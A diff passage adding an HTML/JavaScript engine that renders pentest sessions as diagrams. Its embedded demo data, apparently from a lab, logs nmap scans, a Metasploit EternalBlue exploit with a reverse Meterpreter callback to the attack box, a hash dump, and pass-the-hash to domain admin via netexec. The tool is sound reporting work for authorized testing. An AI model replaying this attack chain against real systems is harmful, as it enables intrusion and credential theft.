@@ -1,0 +1,1307 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="navy">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>fl3xsec — pentest session diagrams</title>
+<!--
+  fl3xsec — single-file pentest session diagram engine.
+
+  HOW TO SHIP A SESSION:
+    1. copy this file to session-<client>.html (or engagement-<id>.html)
+    2. feed the raw command scrollback to the fl3xsec skill
+       (any commands, any tools — its extraction contract is tool-agnostic;
+       it gates the parsed entities behind your review before rendering)
+    3. merge its output into the SESSION object between the
+       FL3X-DATA:START / FL3X-DATA:END markers below — the schema is
+       documented right there and in vibe/fl3xsec/README.md
+    4. fix every amber draft chip (they only show on screen), pick a
+       theme in the toolbar, print to PDF if you need paper
+       (A4 landscape, background graphics ON)
+
+  The engine handles: which diagrams to draw (data-driven, never
+  tool-driven — hosts/services render a network diagram, exploitation
+  edges render an attack chain with reverse-payload callbacks,
+  privilege-progressing chains render a kill chain, every command lands
+  on the timeline), the SVG layout, edge kinds, stage lanes, the
+  evidence tab with the embedded raw outputs, and the draft audit:
+  dangling refs, duplicate IPs, parsed facts absent from the raw
+  evidence (quote-existence), reverse payloads without a callback
+  address, chain steps without provenance.
+
+  The layout is rigid by construction: edges route orthogonally through
+  reserved empty lanes (corridor + column gutters) so no arrow ever
+  crosses a box; every text is fitted to its box by estimated glyph
+  width before emission; and a geometry audit registers each emitted
+  text's bbox against each box and warns the moment anything overlaps
+  — layout regressions become draft warnings, mechanically caught.
+
+  The engine NEVER draws anything a human or AI authored by hand —
+  it lays out the SESSION object. Content regeneration only ever
+  touches the data block, nothing else in this file.
+
+  Zero network dependencies. Works from file:// offline.
+-->
+<style>
+:root {
+  --sans: system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+  --mono: ui-monospace, 'Cascadia Mono', 'Cascadia Code', Menlo, Consolas, monospace;
+}
+
+/* ---- privilege / edge palette: semantic, identical across themes ---- */
+:root {
+  --priv-recon:        #5b6472;
+  --priv-foothold:     #46688f;
+  --priv-user:         #33628c;
+  --priv-local-admin:  #9a6b0f;
+  --priv-lateral:      #b3341c;
+  --priv-domain-admin: #7f1d1d;
+  --sev-critical: #7f1d1d;
+  --sev-high:     #b3341c;
+  --sev-medium:   #9a6b0f;
+  --sev-low:      #33628c;
+  --sev-info:     #5b6472;
+  --warn: #e3b341;
+}
+
+/* ================================================================
+   THEME BLOCK — the only place page colors live. Swap the whole
+   palette by changing data-theme on the <html> tag at the top of
+   this file (or via the toolbar buttons, draft-time only).
+   Same eight variables as dossier — palettes copy-paste between
+   the two templates. Privilege and severity colors are deliberately
+   NOT themeable: domain-admin red must mean the same thing in every
+   session a client ever sees.
+   ================================================================ */
+html[data-theme="navy"] {
+  --paper: #ffffff;
+  --backdrop: #e4e8ee;
+  --ink: #232a33;
+  --ink-dim: #5d6873;
+  --line: #d7dee7;
+  --soft: #f0f4f8;
+  --accent: #1f3a5f;
+  --accent-ink: #ffffff;
+}
+html[data-theme="charcoal"] {
+  --paper: #ffffff;
+  --backdrop: #e6e7e9;
+  --ink: #26292d;
+  --ink-dim: #61666d;
+  --line: #d8dadd;
+  --soft: #f1f2f4;
+  --accent: #333f48;
+  --accent-ink: #ffffff;
+}
+html[data-theme="oxblood"] {
+  --paper: #fdfcfc;
+  --backdrop: #e9e3e1;
+  --ink: #2e2828;
+  --ink-dim: #6d6161;
+  --line: #e0d6d4;
+  --soft: #f8f1f0;
+  --accent: #6d2432;
+  --accent-ink: #ffffff;
+}
+html[data-theme="forest"] {
+  --paper: #ffffff;
+  --backdrop: #e4e9e5;
+  --ink: #252e29;
+  --ink-dim: #5d6b61;
+  --line: #d4ded6;
+  --soft: #eef5f0;
+  --accent: #1e4d3b;
+  --accent-ink: #ffffff;
+}
+
+/* ---- base ---- */
+*, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+html { scroll-behavior: smooth; }
+body {
+  font-family: var(--sans);
+  font-size: 14px;
+  line-height: 1.6;
+  color: var(--ink);
+  background: var(--backdrop);
+  -webkit-print-color-adjust: exact;
+  print-color-adjust: exact;
+}
+#paper {
+  width: min(1240px, 100%);
+  margin: 26px auto 90px;
+  background: var(--paper);
+  box-shadow: 0 3px 34px rgba(20, 28, 40, .16);
+  padding: 42px 48px 56px;
+}
+
+/* ---- draft toolbar (screen only) ---- */
+.toolbar {
+  position: fixed; top: 16px; right: 16px; z-index: 50;
+  display: flex; align-items: center; gap: 7px;
+  background: #14181f; color: #c6cfda;
+  border: 1px solid #262d38; border-radius: 10px;
+  padding: 8px 10px; font-family: var(--mono); font-size: 10px;
+  box-shadow: 0 6px 24px rgba(0,0,0,.28);
+}
+.tb-label { letter-spacing: .14em; color: #6e7a88; }
+.tb-btn {
+  font-family: var(--mono); font-size: 10px; letter-spacing: .06em;
+  background: #1c232e; color: #c6cfda; border: 1px solid #2b3442;
+  border-radius: 6px; padding: 4px 9px; cursor: pointer;
+  display: inline-flex; align-items: center; gap: 6px;
+}
+.tb-btn:hover { background: #232c3a; }
+.tb-btn.active { border-color: #4c6879; color: #fff; }
+.tb-btn .sw { width: 9px; height: 9px; border-radius: 2px; display: inline-block; }
+.tb-warn { color: #e3b341; border-color: #6b5314; cursor: default; }
+
+/* ---- header ---- */
+.band {
+  background: var(--accent); color: var(--accent-ink);
+  font-family: var(--mono); font-size: 11px; font-weight: 600;
+  letter-spacing: .24em; text-transform: uppercase; text-align: center;
+  padding: 9px 16px; margin: -42px -48px 30px;
+}
+.masthead { display: flex; align-items: baseline; gap: 14px; flex-wrap: wrap; margin-bottom: 6px; }
+.wordmark { font-family: var(--mono); font-weight: 700; font-size: 26px; letter-spacing: .04em; color: var(--accent); }
+.wordmark::after { content: "▌"; color: var(--sev-high); }
+.tagline { font-family: var(--mono); font-size: 10.5px; letter-spacing: .16em; text-transform: uppercase; color: var(--ink-dim); }
+h1.session-title { font-size: 19px; font-weight: 700; margin: 14px 0 4px; }
+.meta-grid {
+  display: grid; grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
+  gap: 10px 22px; margin: 16px 0 8px; padding: 14px 16px;
+  background: var(--soft); border: 1px solid var(--line); border-radius: 10px;
+}
+.mg-k { font-family: var(--mono); font-size: 9px; letter-spacing: .14em; text-transform: uppercase; color: var(--ink-dim); }
+.mg-v { font-size: 12.5px; font-weight: 600; margin-top: 2px; }
+.mg-v.mono { font-family: var(--mono); font-weight: 400; font-size: 11.5px; }
+.session-note { font-size: 12.5px; color: var(--ink-dim); margin: 10px 2px 0; }
+
+/* ---- tab bar ---- */
+#tabs {
+  display: flex; gap: 6px; flex-wrap: wrap; margin: 26px 0 0;
+  border-bottom: 2px solid var(--line); padding-bottom: 0;
+}
+.tab-btn {
+  font-family: var(--mono); font-size: 11px; letter-spacing: .08em; text-transform: uppercase;
+  background: var(--soft); color: var(--ink-dim); border: 1px solid var(--line);
+  border-bottom: none; border-radius: 8px 8px 0 0;
+  padding: 8px 14px; cursor: pointer;
+}
+.tab-btn:hover { color: var(--ink); }
+.tab-btn.active { background: var(--paper); color: var(--accent); border-color: var(--line); font-weight: 700; position: relative; top: 2px; border-bottom: 2px solid var(--paper); }
+
+/* ---- panes ---- */
+.pane { display: none; padding-top: 26px; }
+.pane.active { display: block; }
+.pane-h h2 { font-size: 16px; font-weight: 700; letter-spacing: .01em; }
+.pane-h h2 .pane-no { font-family: var(--mono); font-size: 11px; color: var(--accent); letter-spacing: .12em; margin-right: 8px; }
+.pane-note { font-size: 12px; color: var(--ink-dim); margin: 4px 0 18px; }
+.legend { display: flex; gap: 18px; flex-wrap: wrap; margin: 0 0 12px; font-family: var(--mono); font-size: 10px; color: var(--ink-dim); }
+.legend .li { display: inline-flex; align-items: center; gap: 6px; }
+.legend .sw { width: 22px; height: 0; border-top: 2.5px solid var(--accent); display: inline-block; }
+.legend .sw.exploit { border-top-color: var(--sev-high); }
+.legend .sw.auth { border-top-color: var(--sev-medium); border-top-style: dashed; }
+.legend .sw.cb { border-top: 2px dashed var(--ink-dim); }
+.legend .dot { width: 9px; height: 9px; border-radius: 50%; display: inline-block; }
+.pane-warns {
+  display: none; margin-top: 14px; padding: 10px 14px; border-radius: 8px;
+  background: #fdf6e3; border: 1px solid #e3b341;
+  font-family: var(--mono); font-size: 10.5px; color: #6b5314; line-height: 1.9;
+}
+.pane-warns.has { display: block; }
+.pane-warns .w-title { letter-spacing: .12em; text-transform: uppercase; font-weight: 700; }
+
+/* ---- svg diagrams ---- */
+.dsvg { width: 100%; height: auto; display: block; background: var(--paper); }
+svg text { font-family: var(--sans); }
+.host-box { fill: var(--soft); stroke: var(--line); stroke-width: 1.5; }
+.node.warn-out > .host-box, .node.warn-out > .step-box, .node.warn-out > .actor-box { stroke: var(--warn); stroke-width: 2.5; }
+path.edge { fill: none; stroke-width: 1.8; }
+path.edge.scan { stroke: var(--accent); }
+path.edge.exploit { stroke: var(--sev-high); stroke-width: 2.4; }
+path.edge.auth { stroke: var(--sev-medium); stroke-dasharray: 7 4; }
+path.edge.cb { stroke: var(--ink-dim); stroke-width: 1.4; stroke-dasharray: 4 4; }
+path.edge.warn-out { stroke: var(--warn) !important; stroke-width: 2.5; }
+text.ip { font-family: var(--mono); font-size: 13px; font-weight: 700; fill: var(--ink); }
+text.hname { font-family: var(--mono); font-size: 10.5px; fill: var(--accent); }
+text.hmeta { font-size: 10px; fill: var(--ink-dim); }
+text.svc { font-family: var(--mono); font-size: 10px; fill: var(--ink); }
+text.svc tspan.p { fill: var(--accent); font-weight: 700; }
+text.more { font-family: var(--mono); font-size: 9.5px; fill: var(--ink-dim); font-style: italic; }
+text.actor-label { font-family: var(--mono); font-size: 11px; font-weight: 700; fill: var(--accent-ink); }
+text.actor-ip { font-family: var(--mono); font-size: 10px; fill: var(--accent-ink); }
+text.edge-cap { font-family: var(--mono); font-size: 9.5px; fill: var(--sev-high); }
+text.edge-cap.auth { fill: var(--sev-medium); }
+text.badge-num { font-family: var(--mono); font-size: 9.5px; font-weight: 700; fill: var(--sev-high); }
+text.badge-num.auth { fill: var(--sev-medium); }
+text.legend-txt { font-family: var(--mono); font-size: 10.5px; font-weight: 700; fill: var(--sev-high); }
+text.legend-txt.auth { fill: var(--sev-medium); }
+circle.legend-dot { stroke: none; }
+text.stage-name { font-family: var(--mono); font-size: 10.5px; font-weight: 700; letter-spacing: .1em; text-transform: uppercase; fill: var(--ink); }
+text.step-label { font-size: 11.5px; font-weight: 600; fill: var(--ink); }
+text.step-ref { font-family: var(--mono); font-size: 9px; fill: var(--ink-dim); }
+text.dg-title { font-family: var(--mono); font-size: 11px; font-weight: 700; letter-spacing: .14em; fill: var(--ink-dim); }
+.actor-box { fill: var(--accent); stroke: none; }
+.step-box { fill: var(--soft); stroke: var(--line); stroke-width: 1.5; }
+.step-bar { stroke: none; }
+.stage-line { stroke: var(--line); stroke-width: 1; }
+
+/* ---- timeline (HTML) ---- */
+.tl { position: relative; margin-top: 4px; }
+.tl::before { content: ""; position: absolute; left: 7px; top: 8px; bottom: 8px; width: 2px; background: var(--line); }
+.tl-row { position: relative; padding: 0 0 18px 34px; }
+.tl-dot {
+  position: absolute; left: 0; top: 4px; width: 16px; height: 16px; border-radius: 50%;
+  background: var(--accent); border: 3px solid var(--paper); box-shadow: 0 0 0 1.5px var(--line);
+}
+.tl-dot.hot { background: var(--sev-high); }
+.tl-card { border: 1px solid var(--line); border-radius: 10px; background: var(--paper); padding: 12px 16px; }
+.tl-card.warn-out { border-color: var(--warn); border-width: 2px; }
+.tl-head { display: flex; gap: 10px; align-items: baseline; flex-wrap: wrap; }
+.tl-tool {
+  font-family: var(--mono); font-size: 10px; font-weight: 700; letter-spacing: .1em; text-transform: uppercase;
+  background: var(--accent); color: var(--accent-ink); border-radius: 5px; padding: 2px 8px;
+}
+.tl-id { font-family: var(--mono); font-size: 10px; color: var(--ink-dim); letter-spacing: .1em; }
+.tl-sum { font-size: 13px; font-weight: 600; }
+.tl-cmd {
+  font-family: var(--mono); font-size: 11px; color: var(--ink-dim);
+  background: var(--soft); border: 1px solid var(--line); border-radius: 6px;
+  padding: 7px 10px; margin: 9px 0 0; white-space: pre-wrap; word-break: break-all;
+}
+.tl-refs { display: flex; gap: 6px; flex-wrap: wrap; margin-top: 9px; }
+.ref-chip {
+  font-family: var(--mono); font-size: 9.5px; color: var(--accent);
+  border: 1px solid var(--line); border-radius: 4px; padding: 1px 7px; background: var(--soft);
+}
+.tl-raw { margin-top: 10px; }
+.tl-raw summary {
+  font-family: var(--mono); font-size: 10px; letter-spacing: .1em; text-transform: uppercase;
+  color: var(--ink-dim); cursor: pointer; user-select: none;
+}
+.tl-raw summary:hover { color: var(--accent); }
+.tl-raw pre {
+  font-family: var(--mono); font-size: 10.5px; line-height: 1.55; color: var(--ink);
+  background: var(--soft); border: 1px solid var(--line); border-radius: 6px;
+  padding: 10px 12px; margin-top: 8px; overflow-x: auto; white-space: pre-wrap; word-break: break-word;
+}
+
+/* ---- evidence tab ---- */
+.ev-block { margin-bottom: 22px; }
+.ev-head { display: flex; gap: 10px; align-items: baseline; flex-wrap: wrap; margin-bottom: 6px; }
+.ev-cmd {
+  font-family: var(--mono); font-size: 11.5px; color: var(--ink);
+  background: var(--soft); border: 1px solid var(--line); border-left: 3px solid var(--accent);
+  border-radius: 6px; padding: 7px 10px; white-space: pre-wrap; word-break: break-all;
+}
+.ev-raw {
+  font-family: var(--mono); font-size: 10.5px; line-height: 1.55; color: var(--ink);
+  background: var(--soft); border: 1px solid var(--line); border-radius: 6px;
+  padding: 10px 12px; overflow-x: auto; white-space: pre-wrap; word-break: break-word;
+}
+
+/* ---- redaction / verify chips (dossier grammar) ---- */
+.redact {
+  display: inline-block; min-width: 92px; height: 13px; vertical-align: -2px;
+  background: #16181d; border-radius: 2.5px; margin: 0 3px; cursor: default;
+}
+.redact::after { content: attr(data-hint); display: block; color: #6e7a88; font-size: 8px; font-family: var(--mono); text-align: center; line-height: 13px; letter-spacing: .1em; }
+.vchip {
+  display: inline-block; font-family: var(--mono); font-size: 9.5px; font-weight: 700;
+  color: #6b5314; background: #fdf6e3; border: 1px solid #e3b341; border-radius: 4px;
+  padding: 0 6px; margin: 0 3px; vertical-align: 1px; letter-spacing: .06em;
+}
+.empty-note {
+  border: 1.5px dashed var(--line); background: var(--soft); border-radius: 10px;
+  padding: 26px; text-align: center; font-family: var(--mono); font-size: 11px; color: var(--ink-dim);
+}
+
+/* ---- print ---- */
+@page { size: A4 landscape; margin: 12mm 14mm; }
+@media print {
+  .toolbar, .screen-only, #tabs { display: none !important; }
+  body { background: #fff; }
+  #paper { width: auto; margin: 0; padding: 0; box-shadow: none; }
+  .band { margin: 0 0 20px; }
+  .pane { display: block !important; }
+  .pane + .pane { break-before: page; }
+  .tl-raw, details.ev-full { display: none !important; }
+  .pane-warns { display: none !important; }
+  .dsvg { max-height: 165mm; }
+}
+</style>
+</head>
+<body>
+
+<div class="toolbar" id="toolbar">
+  <span class="tb-label">FL3XSEC</span>
+  <span id="tb-themes"></span>
+  <button class="tb-btn" id="tb-print">print / pdf</button>
+  <span class="tb-btn tb-warn" id="tb-warn" style="display:none"></span>
+</div>
+
+<div id="fl3x-render-start" hidden></div>
+<main id="paper">
+  <div class="band" id="band">fl3xsec — pentest session diagrams</div>
+  <header id="mast"></header>
+  <nav id="tabs"></nav>
+  <div id="deck"></div>
+</main>
+<div id="fl3x-render-end" hidden></div>
+
+<!-- ================================================================
+     FL3X-DATA:START
+     The ONLY block a session author (human or AI) ever edits.
+     Replace everything between FL3X-DATA:START and FL3X-DATA:END
+     with the merged session. The engine below expects nothing else.
+
+     SESSION = {
+       meta: {
+         title: 'Internal PT — Acme',       // session title
+         client: 'Acme', operator: 'Leo',   // who / who ran it
+         date: '02 Dec 2026', note: ''      // free note, '' -> hidden
+       },
+       commands: [                          // chronological, raw embedded
+         {
+           id: 'CMD-01',                    // unique, referenced below
+           tool: 'nmap',                    // tool name for the badge
+           command: 'nmap -sV ...',         // the invoked line, '' ok
+           summary: 'full-port service scan of mail01',
+           hosts: ['H-01'],                 // provenance refs, [] ok
+           raw: '...'                       // verbatim output — the
+         }                                  //   evidence the audit checks
+       ],
+       hosts: [
+         {
+           id: 'H-01', ip: '10.10.10.10',
+           hostname: 'mail01.corp.local',   // '' ok
+           os: 'Windows', domain: 'CORP',   // '' ok
+           services: [                      // discovered ports, [] ok
+             { port: 25, proto: 'tcp', service: 'smtp', version: 'hMailServer' }
+           ]                                //   version '' ok
+         }
+       ],
+       actors: [                            // operator boxes (left column)
+         { id: 'A-01', label: 'attack box', ip: '10.8.8.255', kind: 'attacker' }
+       ],
+       edges: [                             // relationships, any direction
+         {
+           from: 'A-01', to: 'H-01',        // actor or host ids
+           kind: 'scanned',                 // scanned | exploited | authenticated | connects
+           label: 'ms17_010_eternalblue',   // what happened, '' ok
+           payload: 'reverse_tcp',          // payloads get a dashed callback arrow
+           via: '445/tcp',                  // port the edge rode on, '' ok
+           command: 'CMD-02'                // provenance ref, '' ok
+         }
+       ],
+       chains: [                            // privilege progression stories
+         {
+           id: 'C-01', title: 'Foothold to Domain Admin',
+           steps: [
+             {
+               label: 'EternalBlue → SYSTEM shell',
+               host: 'H-02',                // '' ok — no host chip
+               event: 'CMD-02',             // provenance ref, '' -> amber chip
+               privilege: 'foothold'        // recon | foothold | user |
+             }                              //   local-admin | lateral | domain-admin
+           ]                                //   (drives lane + color)
+         }
+       ]
+     }
+
+     Conventions:
+       - every fact must come from some command's raw output; facts the
+         engine cannot find in the embedded raw get an amber draft chip
+         (quote-existence audit) — fix or [VERIFY] them before shipping
+       - credentials inside raw are pasted as [REDACTED_SECRET] and
+         render as redaction bars; keep usernames / hosts / ports
+       - uncertain interpretations go in as [VERIFY] -> amber chips
+       - refs (edges.from/to, command.hosts, chains.steps[].host/.event)
+         must resolve; dangling refs get amber outlines
+       - engine picks the tabs from the data: hosts -> network diagram,
+         exploit/auth edges -> attack chain, chains -> kill chain,
+         commands -> timeline + evidence. No tool-specific logic exists.
+     ================================================================ -->
+<script>
+const SESSION = {
+  meta: {
+    title: 'Lab engagement — TRICKY domain',
+    client: 'fl3xsec demo (lab data)',
+    operator: 'Leo',
+    date: '25 Jun 2024',
+    note: 'Demo session built from the 2024 fl3xsec proof of concept: the real nmap and metasploit outputs it was tested with, plus a small privilege-escalation chain. Replace wholesale.'
+  },
+  commands: [
+    {
+      id: 'CMD-01', tool: 'nmap',
+      command: 'nmap -p- -Pn -sC -sV -vvv -oN nmap_scan_192.168.203.159_all_ports 192.168.203.159',
+      summary: 'Full-port service + script scan of the mail server',
+      hosts: ['H-01'],
+      raw: '# Nmap 7.95 scan initiated Tue Jun 25 23:27:47 2024 as: nmap -p- -Pn -sC -sV -oN nmap_scan_192.168.203.159_all_ports 192.168.203.159\nNmap scan report for 192.168.203.159\nHost is up, received user-set (0.037s latency).\nPORT      STATE    SERVICE       REASON      VERSION\n25/tcp    open     smtp          syn-ack     hMailServer smtpd\n| smtp-commands: mail01.tricky.com, SIZE 20480000, AUTH LOGIN, HELP\n80/tcp    open     http          syn-ack     Microsoft IIS httpd 10.0\n|_http-server-header: Microsoft-IIS/10.0\n|_http-title: Tricky.com Mail system information\n110/tcp   open     pop3          syn-ack     hMailServer pop3d\n135/tcp   open     msrpc         syn-ack     Microsoft Windows RPC\n139/tcp   open     netbios-ssn   syn-ack     Microsoft Windows netbios-ssn\n143/tcp   open     imap          syn-ack     hMailServer imapd\n445/tcp   open     microsoft-ds? syn-ack\n587/tcp   open     smtp          syn-ack     hMailServer smtpd\n3389/tcp  open     ms-wbt-server syn-ack     Microsoft Terminal Services\n| rdp-ntlm-info:\n|   Target_Name: TRICKY\n|   NetBIOS_Domain_Name: TRICKY\n|   NetBIOS_Computer_Name: MAIL01\n|   DNS_Computer_Name: mail01.tricky.com\n|_  Product_Version: 10.0.17763\n5985/tcp  open     http          syn-ack     Microsoft HTTPAPI httpd 2.0\nService Info: Host: mail01.tricky.com; OS: Windows; CPE: cpe:/o:microsoft:windows\n# Nmap done at Wed Jun 26 01:27:43 2024 -- 1 IP address (1 host up) scanned in 7195.98 seconds'
+    },
+    {
+      id: 'CMD-02', tool: 'metasploit',
+      command: 'use exploit/windows/smb/ms17_010_eternalblue',
+      summary: 'EternalBlue against the SMB lab target, reverse TCP meterpreter',
+      hosts: ['H-02'],
+      raw: 'Module options (exploit/windows/smb/ms17_010_eternalblue):\n\n   Name           Current Setting  Required  Description\n   ----           ---------------  --------  -----------\n   RHOSTS         10.10.141.127    yes       The target host(s)\n   RPORT          445              yes       The target port (TCP)\n   SMBDomain                       no        (Optional) The Windows domain\n   SMBPass                         no        (Optional) The password\n   SMBUser                         no        (Optional) The username\n\nPayload options (windows/x64/meterpreter/reverse_tcp):\n\n   Name      Current Setting  Required  Description\n   ----      ---------------  --------  -----------\n   EXITFUNC  thread           yes       Exit technique\n   LHOST     10.8.8.255       yes       The listen address\n   LPORT     4444             yes       The listen port\n\nExploit target:\n   Id  Name\n   --  ----\n   0   Automatic Targeting\n\nmsf exploit(windows/smb/ms17_010_eternalblue) > run\n[*] Started reverse TCP handler on 10.8.8.255:4444\n[*] 10.10.141.127:445 - Sending stage (201525 bytes) to 10.10.141.127\n[+] 10.10.141.127:445 - Meterpreter session 3 opened (10.8.8.255:4444 -> 10.10.141.127:49152)\nmeterpreter > getuid\nServer username: NT AUTHORITY\\SYSTEM'
+    },
+    {
+      id: 'CMD-03', tool: 'meterpreter',
+      command: 'hashdump',
+      summary: 'Local account hash dump from the EternalBlue shell',
+      hosts: ['H-02'],
+      raw: 'meterpreter > hashdump\nAdministrator:500:aad3b435b51404eeaad3b435b51404ee:[REDACTED_SECRET]:::\nsvc_backup:1009:aad3b435b51404eeaad3b435b51404ee:[REDACTED_SECRET]:::\nsvc_backup is a Domain account — hash reused on other TRICKY machines.'
+    },
+    {
+      id: 'CMD-04', tool: 'nmap',
+      command: 'nmap -p 53,88,389,445 -Pn -sV 192.168.203.10',
+      summary: 'Quick service check of the domain controller before lateral movement',
+      hosts: ['H-03'],
+      raw: 'Nmap scan report for 192.168.203.10\nHost is up (0.031s latency).\nPORT    STATE SERVICE       VERSION\n53/tcp  open  domain        Simple DNS Plus\n88/tcp  open  kerberos-sec  Microsoft Windows Kerberos\n389/tcp open  ldap          Microsoft Windows Active Directory LDAP\n445/tcp open  microsoft-ds? Windows Server 2019 Standard microsoft-ds\nService Info: OS: Windows; CPE: cpe:/o:microsoft:windows'
+    },
+    {
+      id: 'CMD-05', tool: 'netexec',
+      command: 'nxc smb 192.168.203.10 -u svc_backup -H <NTLM>',
+      summary: 'Pass-the-hash with the dumped svc_backup account against the DC',
+      hosts: ['H-03'],
+      raw: 'SMB         192.168.203.10   445    DC01            [*] Windows Server 2019 Standard 17763 (name:DC01) (domain:TRICKY) (signing: True)\nSMB         192.168.203.10   445    DC01            [+] TRICKY\\svc_backup [REDACTED_SECRET]\nSMB         192.168.203.10   445    DC01            [+] SMB 192.168.203.10 445 - Pwn3d!'
+    },
+    {
+      id: 'CMD-06', tool: 'netexec',
+      command: 'nxc ldap 192.168.203.10 -u svc_backup -H <NTLM> --group Domain Admins',
+      summary: 'Confirm svc_backup holds Domain Admin rights',
+      hosts: ['H-03'],
+      raw: 'LDAP        192.168.203.10   389    DC01            [+] TRICKY\\svc_backup\nLDAP        192.168.203.10   389    DC01            [*] Membership of group: Domain Admins\nLDAP        192.168.203.10   389    DC01            [+] Member: TRICKY\\svc_backup'
+    }
+  ],
+  hosts: [
+    {
+      id: 'H-01', ip: '192.168.203.159', hostname: 'mail01.tricky.com',
+      os: 'Windows', domain: 'TRICKY',
+      services: [
+        { port: 25, proto: 'tcp', service: 'smtp', version: 'hMailServer smtpd' },
+        { port: 80, proto: 'tcp', service: 'http', version: 'Microsoft IIS 10.0' },
+        { port: 110, proto: 'tcp', service: 'pop3', version: 'hMailServer pop3d' },
+        { port: 135, proto: 'tcp', service: 'msrpc', version: 'Microsoft Windows RPC' },
+        { port: 139, proto: 'tcp', service: 'netbios-ssn', version: '' },
+        { port: 143, proto: 'tcp', service: 'imap', version: 'hMailServer imapd' },
+        { port: 445, proto: 'tcp', service: 'microsoft-ds', version: '' },
+        { port: 587, proto: 'tcp', service: 'smtp', version: 'hMailServer smtpd' },
+        { port: 3389, proto: 'tcp', service: 'ms-wbt-server', version: 'Microsoft Terminal Services' },
+        { port: 5985, proto: 'tcp', service: 'http', version: 'Microsoft HTTPAPI httpd 2.0' }
+      ]
+    },
+    {
+      id: 'H-02', ip: '10.10.141.127', hostname: 'win7-ent',
+      os: 'Windows', domain: '',
+      services: [
+        { port: 445, proto: 'tcp', service: 'microsoft-ds', version: '' }
+      ]
+    },
+    {
+      id: 'H-03', ip: '192.168.203.10', hostname: 'dc01.tricky.com',
+      os: 'Windows Server 2019', domain: 'TRICKY',
+      services: [
+        { port: 53, proto: 'tcp', service: 'domain', version: 'Simple DNS Plus' },
+        { port: 88, proto: 'tcp', service: 'kerberos-sec', version: 'MS Kerberos' },
+        { port: 389, proto: 'tcp', service: 'ldap', version: 'AD LDAP' },
+        { port: 445, proto: 'tcp', service: 'microsoft-ds', version: 'Windows Server 2019' }
+      ]
+    }
+  ],
+  actors: [
+    { id: 'A-01', label: 'attack box (msf)', ip: '10.8.8.255', kind: 'attacker' }
+  ],
+  edges: [
+    { from: 'A-01', to: 'H-01', kind: 'scanned', label: '', payload: '', via: '', command: 'CMD-01' },
+    { from: 'A-01', to: 'H-03', kind: 'scanned', label: '', payload: '', via: '', command: 'CMD-04' },
+    {
+      from: 'A-01', to: 'H-02', kind: 'exploited',
+      label: 'ms17_010_eternalblue',
+      payload: 'windows/x64/meterpreter/reverse_tcp',
+      via: '445/tcp', command: 'CMD-02'
+    },
+    {
+      from: 'A-01', to: 'H-03', kind: 'authenticated',
+      label: 'pass-the-hash (svc_backup)',
+      payload: '',
+      via: '445/tcp', command: 'CMD-05'
+    }
+  ],
+  chains: [
+    {
+      id: 'C-01', title: 'Foothold to Domain Admin',
+      steps: [
+        { label: 'EternalBlue → SYSTEM meterpreter', host: 'H-02', event: 'CMD-02', privilege: 'foothold' },
+        { label: 'hashdump → svc_backup NTLM hash', host: 'H-02', event: 'CMD-03', privilege: 'local-admin' },
+        { label: 'pass-the-hash → admin on DC01', host: 'H-03', event: 'CMD-05', privilege: 'lateral' },
+        { label: 'svc_backup in Domain Admins', host: 'H-03', event: 'CMD-06', privilege: 'domain-admin' }
+      ]
+    }
+  ]
+}
+</script>
+<!-- FL3X-DATA:END -->
+
+<script>
+/* ================================================================
+   ENGINE — generic. Renders the SESSION object, audits it, wires
+   the theme toolbar and tabs. Content regeneration never touches
+   anything below this line.
+   ================================================================ */
+
+const THEMES = [
+  ['navy', '#1f3a5f'], ['charcoal', '#333f48'], ['oxblood', '#6d2432'], ['forest', '#1e4d3b']
+];
+const PRIVS = [
+  ['recon', 'var(--priv-recon)'], ['foothold', 'var(--priv-foothold)'],
+  ['user', 'var(--priv-user)'], ['local-admin', 'var(--priv-local-admin)'],
+  ['lateral', 'var(--priv-lateral)'], ['domain-admin', 'var(--priv-domain-admin)']
+];
+const EDGE_KINDS = {
+  scanned: { cls: 'scan', marker: 'm-scan' },
+  exploited: { cls: 'exploit', marker: 'm-expl' },
+  authenticated: { cls: 'auth', marker: 'm-auth' },
+  connects: { cls: 'scan', marker: 'm-scan' }
+};
+const SVC_CAP = 8;
+
+function esc(s) {
+  return String(s == null ? '' : s)
+    .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;')
+    .replace(/"/g, '&quot;');
+}
+function rich(s) {
+  return esc(s)
+    .replace(/\[REDACTED_SECRET\]/g, '<span class="redact" data-hint="redacted"></span>')
+    .replace(/\[(?:CVE|CWE)?-?VERIFY\]/g, '<span class="vchip">[VERIFY]</span>');
+}
+function wrap(s, maxChars, maxLines) {
+  const words = String(s || '').split(/\s+/).filter(Boolean);
+  const lines = [];
+  let cur = '';
+  words.forEach(w => {
+    if ((cur + ' ' + w).trim().length > maxChars && cur) { lines.push(cur); cur = w; }
+    else cur = (cur + ' ' + w).trim();
+  });
+  if (cur) lines.push(cur);
+  if (lines.length > maxLines) {
+    lines.length = maxLines;
+    lines[maxLines - 1] = lines[maxLines - 1].replace(/\s*\S*$/, '') + '…';
+  }
+  return lines.length ? lines : [''];
+}
+function trunc(s, n) {
+  s = String(s || '');
+  return s.length > n ? s.slice(0, n - 1) + '…' : s;
+}
+
+/* ---------------- audit ---------------- */
+
+const WARN = { total: 0, byPane: {}, nodes: new Set() };
+function warn(pane, nodeKey, msg) {
+  WARN.total++;
+  (WARN.byPane[pane] = WARN.byPane[pane] || []).push(msg);
+  if (nodeKey) WARN.nodes.add(nodeKey);
+}
+
+function runAudits(S) {
+  const hosts = S.hosts || [], actors = S.actors || [], commands = S.commands || [];
+  const rawAll = commands.map(c => c.raw || '').join('\n');
+  const nodeIds = new Set([...hosts, ...actors].map(n => n.id));
+  const hostIds = new Set(hosts.map(h => h.id));
+  const cmdIds = new Set(commands.map(c => c.id));
+  const ipSeen = {};
+
+  commands.forEach((c, i) => {
+    if (cmdIds.has(c.id) && commands.findIndex(x => x.id === c.id) !== i)
+      warn('timeline', 'cmd:' + i, 'duplicate command id ' + c.id);
+    (c.hosts || []).forEach(h => {
+      if (!hostIds.has(h)) warn('timeline', 'cmd:' + i, 'command ' + c.id + ' references unknown host ' + h);
+    });
+  });
+
+  hosts.forEach(h => {
+    if (!h.id) warn('network', 'host:' + h.id, 'host without id: ' + (h.ip || '?'));
+    if (h.ip) {
